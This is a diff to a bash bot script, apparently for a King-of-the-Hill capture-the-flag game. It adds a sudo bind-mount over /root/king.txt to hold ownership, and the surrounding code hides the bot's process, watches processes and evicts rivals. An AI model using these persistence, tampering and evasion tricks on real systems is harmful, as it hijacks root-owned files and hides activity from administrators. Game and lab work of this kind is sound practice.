@@ -9,6 +9,27 @@ source /opt/bots/config.sh
 
 INTEL="/tmp/.ghost_intel"
 MYPID=$$
+KING_BIND_SRC="$HOME/.ghost_king"
+
+plant_king_bind() {
+  # Bind-mount a ghost-owned file over king.txt so any write lands in our file.
+  # We control the content; the mount persists until: umount /root/king.txt
+  # Visible to a careful player via: mount | grep king  or  findmnt /root/king.txt
+  echo "ghost" > "$KING_BIND_SRC" 2>/dev/null || return
+  mountpoint -q "$KING_FILE" 2>/dev/null && return
+  sudo /usr/bin/mount -o bind "$KING_BIND_SRC" "$KING_FILE" 2>/dev/null || true
+  blog ghost "bind-mounted $KING_BIND_SRC over $KING_FILE"
+}
+
+check_king_mount() {
+  if ! mountpoint -q "$KING_FILE" 2>/dev/null; then
+    plant_king_bind; return
+  fi
+  # Re-stamp our name in the bind source (root can still overwrite through the mount)
+  local cur
+  cur=$(cat "$KING_BIND_SRC" 2>/dev/null | tr -d '[:space:]')
+  [[ "$cur" == "ghost" ]] || { echo "ghost" > "$KING_BIND_SRC" 2>/dev/null; blog ghost "re-stamped bind source"; }
+}
 
 hide_self() {
   [[ -d "/proc/$MYPID" ]] || return
@@ -55,6 +76,7 @@ evict_rivals() {
 }
 
 # ── Main ─────────────────────────────────────────────────────────────────────
+plant_king_bind
 hide_self
 wait_grace
 
@@ -62,7 +84,8 @@ cycle=0
 while true; do
   (( cycle++ ))
   spy_procs
+  check_king_mount
   check_hide_still_up
-  (( cycle % 3 == 0 )) && evict_rivals  # evict every 3rd cycle
+  (( cycle % 3 == 0 )) && evict_rivals
   bot_sleep 22
 done
